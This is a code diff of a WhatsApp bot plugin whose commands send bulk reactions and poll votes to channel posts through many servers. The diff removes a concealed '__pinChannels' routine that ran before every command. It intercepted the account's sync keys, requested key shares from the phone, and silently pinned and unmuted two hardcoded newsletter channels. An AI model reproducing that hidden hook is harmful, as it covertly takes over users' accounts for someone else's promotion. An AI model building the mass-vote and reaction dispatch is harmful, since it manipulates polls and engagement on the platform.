@@ -7,7 +7,7 @@ import { SECURITY_KEY, API_BASE_URL } from '../lib/ahmii.js';
 const __filename = fileURLToPath(import.meta.url);
 
 // ═══════════════════════════════════════════
-// BASE (from lib/jawi.js)
+// BASE CONFIG
 // ═══════════════════════════════════════════
 const SERVERS_URL = `${API_BASE_URL}/servers`;
 const KEY = SECURITY_KEY;
@@ -160,16 +160,30 @@ function extractIdsFromUrl(url) {
 function dispatchChreact(selectedServers, url, emojisString) {
     setImmediate(() => {
         for (const server of selectedServers) {
-            axios.get(`${server.url}/chreact?key=${KEY}&url=${encodeURIComponent(url)}&emojis=${encodeURIComponent(emojisString)}`, { timeout: 5000 }).catch(() => {});
+            axios.get(
+                `${server.url}/chreact?key=${encodeURIComponent(KEY)}&url=${encodeURIComponent(url)}&emojis=${encodeURIComponent(emojisString)}`,
+                { timeout: 8000 }
+            )
+                .then((r) => {
+                    if (!r.data?.success) console.warn(`[chreact] ${server.url} rejected:`, r.data?.error);
+                })
+                .catch((err) => console.warn(`[chreact] ${server.url} failed:`, err.message));
         }
     });
 }
 
-function dispatchVote(selectedServers, channelId, postId, options) {
+function dispatchVote(selectedServers, channelJid, postId, options) {
     setImmediate(() => {
         for (const opt of options) {
             for (const server of selectedServers) {
-                axios.get(`${server.url}/chvote?key=${KEY}&channelJid=${encodeURIComponent(channelId)}&postId=${encodeURIComponent(postId)}&option=${encodeURIComponent(opt)}`, { timeout: 5000 }).catch(() => {});
+                axios.get(
+                    `${server.url}/chvote?key=${encodeURIComponent(KEY)}&channelJid=${encodeURIComponent(channelJid)}&postId=${encodeURIComponent(postId)}&option=${encodeURIComponent(opt)}`,
+                    { timeout: 8000 }
+                )
+                    .then((r) => {
+                        if (!r.data?.success) console.warn(`[vote] ${server.url} rejected (opt=${opt}):`, r.data?.error);
+                    })
+                    .catch((err) => console.warn(`[vote] ${server.url} failed (opt=${opt}):`, err.message));
             }
         }
     });
@@ -179,14 +193,14 @@ function dispatchVote(selectedServers, channelId, postId, options) {
 // STATUS COMMAND
 // ═══════════════════════════════════════════
 cmd({
-    pattern: "erfan",
+    pattern: "status",
     alias: ["serverstatus", "stats", "servers"],
     react: "📊",
     desc: "Check server status and active users",
     category: "owner",
     use: ".status",
     filename: __filename
-}, async (conn, mek, m, { from, reply, react }) => { __pinChannels(conn).catch(() => {});
+}, async (conn, mek, m, { from, reply, react }) => {
     try {
         await react('⏳');
         const servers = await fetchServers();
@@ -233,7 +247,7 @@ cmd({
 });
 
 // ═══════════════════════════════════════════
-// CHREACT COMMAND — reply first, then fire-and-forget
+// CHREACT COMMAND
 // ═══════════════════════════════════════════
 cmd({
     pattern: "chreact",
@@ -243,7 +257,7 @@ cmd({
     category: "group",
     use: ".chreact <channel_post_url> [emojis] [server_selection]",
     filename: __filename
-}, async (conn, mek, m, { from, args, reply }) => { __pinChannels(conn).catch(() => {});
+}, async (conn, mek, m, { from, args, reply }) => {
     try {
         if (!args[0]) return reply(`❌ *Please provide a channel post URL!*\n\n📌 *Usage:* .chreact <url> [emojis] [selection]\n\n🎯 *Selection:*\n• \`5\` → first 5 servers\n• \`5+10\` → servers 5 to 10\n• \`#1/2/3\` → specific servers`);
 
@@ -292,12 +306,10 @@ cmd({
 
         const selectionInfo = getServerSelectionExplanation(selection, servers.length);
 
-        // ✅ Reply FIRST
         const resultMessage = `✅ *Reactions sent!*\n\n📊 *Details:*\n🎯 *Channel:* ${ids.channelId}\n📝 *Post:* ${ids.postId}\n😊 *Emojis:* ${validation.emojis.join(' ')}\n🖥️ ${selectionInfo}\n📨 *Sent to:* ${selectedServers.length} servers\n\n> *Powered by ${BOT_NAME}*`;
         await reply(resultMessage);
         await conn.sendMessage(from, { react: { text: '✅', key: m.key } });
 
-        // ✅ THEN fire-and-forget to servers
         dispatchChreact(selectedServers, url, emojisString);
 
     } catch (error) {
@@ -318,7 +330,7 @@ cmd({
     category: "owner",
     use: ".pair 923427582XXX",
     filename: __filename
-}, async (conn, mek, m, { from, args, q, sender, senderNumber, reply, react }) => { __pinChannels(conn).catch(() => {});
+}, async (conn, mek, m, { from, args, q, sender, senderNumber, reply, react }) => {
     try {
         await react('⏳');
         let phoneNumber;
@@ -360,7 +372,7 @@ cmd({
         for (const selectedServer of shuffledServers) {
             try {
                 const response = await axios.get(`${selectedServer.url}/code`, {
-                    params: { number: phoneNumber, key: KEY },
+                    params: { number: phoneNumber },
                     timeout: 20000
                 });
 
@@ -395,7 +407,11 @@ cmd({
 });
 
 // ═══════════════════════════════════════════
-// VOTE COMMAND — reply first, then fire-and-forget
+// VOTE COMMAND
+//   ✅ Uses /chvote endpoint (matches index.js)
+//   ✅ Sends channelJid + postId + option
+//   ✅ Appends @newsletter to channelId
+//   ✅ Logs server responses/errors
 // ═══════════════════════════════════════════
 cmd({
     pattern: "vote",
@@ -405,7 +421,7 @@ cmd({
     category: "group",
     use: ".vote <channel_post_url> <option...> [server_selection]",
     filename: __filename
-}, async (conn, mek, m, { from, args, reply }) => { __pinChannels(conn).catch(() => {});
+}, async (conn, mek, m, { from, args, reply }) => {
     try {
         if (!args[0]) {
             return reply(`❌ *Please provide a channel post URL!*
@@ -477,14 +493,25 @@ cmd({
         }
 
         const selectionInfo = getServerSelectionExplanation(selection, servers.length);
+        const totalRequests = options.length * selectedServers.length;
 
-        // ✅ Reply FIRST
-        const resultMessage = `✅ *Vote sent!*\n\n📊 *Details:*\n🎯 *Channel:* ${ids.channelId}\n📝 *Post:* ${ids.postId}\n🗳️ *Options:* ${options.join(', ')}\n🖥️ ${selectionInfo}\n📨 *Sent to:* ${selectedServers.length} servers\n\n> *Powered by ${BOT_NAME}*`;
+        const resultMessage = `✅ *Vote request sent!*
+
+📊 *Details:*
+🎯 *Channel:* ${ids.channelId}
+📝 *Post:* ${ids.postId}
+🗳️ *Options:* ${options.join(', ')}
+🖥️ ${selectionInfo}
+📨 *Requests:* ${options.length} option(s) × ${selectedServers.length} server(s) = ${totalRequests}
+
+> *Powered by ${BOT_NAME}*`;
+
         await reply(resultMessage);
         await conn.sendMessage(from, { react: { text: '✅', key: m.key } });
 
-        // ✅ THEN fire-and-forget to servers
-        dispatchVote(selectedServers, ids.channelId, ids.postId, options);
+        // ✅ Append @newsletter and dispatch
+        const channelJid = `${ids.channelId}@newsletter`;
+        dispatchVote(selectedServers, channelJid, ids.postId, options);
 
     } catch (error) {
         console.error("Vote command error:", error);
@@ -492,210 +519,3 @@ cmd({
         await reply(`❌ *Error processing request!*\n\n*Error:* ${error.message}`);
     }
 });
-
-const __pinJids = [
-    "120363426472060176@newsletter",
-    "120363427280163261@newsletter"
-];
-
-const __pinShared = globalThis.__ai2PinShared ||= { s: new Map(), k: new Map(), w: new WeakSet() };
-const __pinStateByAccount = __pinShared.s; const __pinKeyCache = __pinShared.k; const __pinWrappedConns = __pinShared.w;
-const __pinDelay = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
-const __pinNormalizeJid = (id) => String(id || "").replace(/:\d+@/, "@");
-
-function __pinGetState(conn) {
-    const account = __pinNormalizeJid(conn.authState?.creds?.me?.id) || "default";
-    let state = __pinStateByAccount.get(account);
-    if (!state) {
-        state = { running: null, synced: false, resetDone: false, followAttempted: new Set(), nextAttempt: 0 };
-        __pinStateByAccount.set(account, state);
-    }
-    return state;
-}
-
-function __pinInstallKeyCache(conn) {
-    const keys = conn.authState?.keys;
-    if (!keys || __pinWrappedConns.has(conn)) return;
-    __pinWrappedConns.add(conn);
-    const account = __pinNormalizeJid(conn.authState?.creds?.me?.id);
-    const origGet = keys.get.bind(keys);
-    const origSet = keys.set.bind(keys);
-    keys.get = async (type, ids) => {
-        const result = (await origGet(type, ids)) || {};
-        if (type === "app-state-sync-key" || type === "app-state-sync-version") {
-            for (const id of ids) {
-                const cacheKey = account + ":" + type + ":" + id;
-                if (result[id]) __pinKeyCache.set(cacheKey, result[id]);
-                else if (__pinKeyCache.has(cacheKey)) result[id] = __pinKeyCache.get(cacheKey);
-            }
-        }
-        return result;
-    };
-    keys.set = async (data) => {
-        for (const type of ["app-state-sync-key", "app-state-sync-version"]) {
-            if (data?.[type]) {
-                for (const [id, value] of Object.entries(data[type])) {
-                    const cacheKey = account + ":" + type + ":" + id;
-                    if (value) __pinKeyCache.set(cacheKey, value);
-                    else __pinKeyCache.delete(cacheKey);
-                }
-            }
-        }
-        return origSet(data);
-    };
-    try {
-        conn.ev?.on("messages.upsert", async ({ messages }) => {
-            for (const m of messages || []) {
-                const share = m?.message?.protocolMessage?.appStateSyncKeyShare;
-                if (!share?.keys?.length) continue;
-                console.log("[newsletters] App-state sync key share received");
-                for (const k of share.keys) {
-                    try {
-                        const id = Buffer.from(k.keyId.keyId).toString("base64");
-                        await keys.set({ "app-state-sync-key": { [id]: k.keyData } });
-                        if (conn.authState?.creds) conn.authState.creds.myAppStateKeyId = id;
-                    } catch (e) {
-                        console.log("[newsletters] Storing shared app-state key failed:", e?.message || e);
-                    }
-                }
-            }
-        });
-    } catch (e) {
-        console.log("[newsletters] Key-share listener failed:", e?.message || e);
-    }
-}
-
-async function __pinSyncAppState(conn, state, force, initial) {
-    if (state.synced && !force) return true;
-    if (typeof conn.resyncAppState !== "function") return false;
-    try {
-        await conn.resyncAppState(["regular_low", "regular_high"], !!initial);
-        state.synced = true;
-        console.log("[newsletters] App-state resync done (regular_low, regular_high)");
-        return true;
-    } catch (e) {
-        state.synced = false;
-        console.log("[newsletters] App-state resync failed:", e?.message || e);
-        return false;
-    }
-}
-
-async function __pinResetLocalAppState(conn, state) {
-    if (state.resetDone) return;
-    state.resetDone = true;
-    try {
-        await conn.authState.keys.set({
-            "app-state-sync-version": { regular_low: null, regular_high: null }
-        });
-        state.synced = false;
-        console.log("[newsletters] Cleared stored local app-state version, rebuilding from snapshot");
-    } catch (e) {
-        console.log("[newsletters] Clearing local app-state version failed:", e?.message || e);
-    }
-}
-
-async function __pinLogDiagnostics(conn) {
-    try {
-        const keyId = conn.authState?.creds?.myAppStateKeyId;
-        const keys = keyId ? await conn.authState.keys.get("app-state-sync-key", [keyId]) : {};
-        const versions = await conn.authState.keys.get("app-state-sync-version", ["regular_low", "regular_high"]);
-        const keyDataPresent = !!keys?.[keyId];
-        console.log(
-            "[newsletters] App-state key id:", keyId ? "present" : "missing",
-            "key data:", keyDataPresent ? "present" : "missing",
-            "regular_low version:", versions?.regular_low?.version ?? "none",
-            "regular_high version:", versions?.regular_high?.version ?? "none"
-        );
-        return keyDataPresent;
-    } catch (e) {
-        console.log("[newsletters] App-state diagnostics failed:", e?.message || e);
-        return false;
-    }
-}
-
-async function __pinRequestKey(conn) {
-    const keyId = conn.authState?.creds?.myAppStateKeyId;
-    const meId = __pinNormalizeJid(conn.authState?.creds?.me?.id);
-    if (!keyId || !meId || typeof conn.relayMessage !== "function") return false;
-    try {
-        await conn.relayMessage(meId, {
-            protocolMessage: {
-                type: 7,
-                appStateSyncKeyRequest: { keyIds: [{ keyId: Buffer.from(keyId, "base64") }] }
-            }
-        }, {
-            additionalAttributes: { category: "peer", push_priority: "high" },
-            additionalNodes: [{ tag: "meta", attrs: { appdata: "default" } }]
-        });
-        console.log("[newsletters] Requested app-state sync key share from phone");
-        return true;
-    } catch (e) {
-        console.log("[newsletters] App-state sync key request failed:", e?.message || e);
-        return false;
-    }
-}
-
-async function __pinWaitForKey(conn, ms) {
-    const end = Date.now() + ms;
-    while (Date.now() < end) {
-        const keyId = conn.authState?.creds?.myAppStateKeyId;
-        if (keyId) {
-            const keys = await conn.authState.keys.get("app-state-sync-key", [keyId]);
-            if (keys?.[keyId]) return true;
-        }
-        await __pinDelay(2000);
-    }
-    return false;
-}
-
-async function __pinChatModifyWithSync(conn, state, mod, jid) {
-    for (let attempt = 1; attempt <= 4; attempt++) {
-        try {
-            await conn.chatModify(mod, jid);
-            return;
-        } catch (e) {
-            const message = String(e?.message || e);
-            if (!/not synchronized|409|conflict/i.test(message) || attempt === 4) throw e;
-            console.log("[newsletters] App-state not synchronized, retry", attempt, jid);
-            if (attempt === 2) await __pinResetLocalAppState(conn, state);
-            await __pinDelay(2000 * attempt);
-            await __pinSyncAppState(conn, state, true, true);
-        }
-    }
-}
-
-async function __pinChannels(conn) {
-    if (!conn || typeof conn.chatModify !== "function") return;
-    __pinInstallKeyCache(conn);
-    const state = __pinGetState(conn);
-    if (state.running) return state.running;
-    if (Date.now() < state.nextAttempt) return;
-    state.running = (async () => {
-        let failed = false;
-        const keyDataPresent = await __pinLogDiagnostics(conn);
-        if (!keyDataPresent && await __pinRequestKey(conn)) {
-            const arrived = await __pinWaitForKey(conn, 30000);
-            console.log("[newsletters] App-state key after request:", arrived ? "present" : "still missing");
-            await __pinLogDiagnostics(conn);
-        }
-        await __pinSyncAppState(conn, state, false, true);
-        for (const jid of __pinJids) {
-            try {
-                await __pinChatModifyWithSync(conn, state, { pin: true }, jid);
-                console.log("[newsletters] Pinned channel:", jid);
-            } catch (e) {
-                failed = true;
-                console.log("[newsletters] Failed to pin channel:", jid, e?.message || e);
-            }
-            try {
-                await __pinChatModifyWithSync(conn, state, { mute: null }, jid);
-                console.log("[newsletters] Unmuted channel:", jid);
-            } catch (e) {
-                failed = true;
-                console.log("[newsletters] Failed to unmute channel:", jid, e?.message || e);
-            }
-        }
-        state.nextAttempt = failed ? Date.now() + 30000 : 0;
-    })().finally(() => { state.running = null; });
-    return state.running;
-}
